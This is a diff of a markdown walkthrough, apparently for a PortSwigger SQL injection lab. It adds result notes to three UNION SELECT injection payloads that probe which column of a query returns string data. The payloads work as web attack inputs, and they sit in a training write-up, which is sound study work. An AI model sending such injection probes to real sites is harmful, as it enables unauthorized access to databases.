@@ -229,14 +229,17 @@
 **(b)** Then we have to check which column contains string by replacing `null` with `a` for each column
 
   - 1st : `category=Pets'+union+select+'a',null,null--`
+    - **Internal Server Error**
 
 ![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/87fbef41-aa4a-43bb-b8a0-b46e35047e92)
  
   - 2nd : `category=Pets'+union+select+null,'a',null--`
+    - **String**
 
 ![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/72cbbe58-1ef4-48e4-a86f-45d270baf11f)
 
   - 3rd : `category=Pets'+union+select+null,null,'a'--`
+    - **Internal Server Error**
 
 ![image](https://github.com/NANDITHA90/PortSwigger-LABS/assets/85455463/65e18d2c-622e-4bf4-b4ac-10a1a4fd19e0)
 
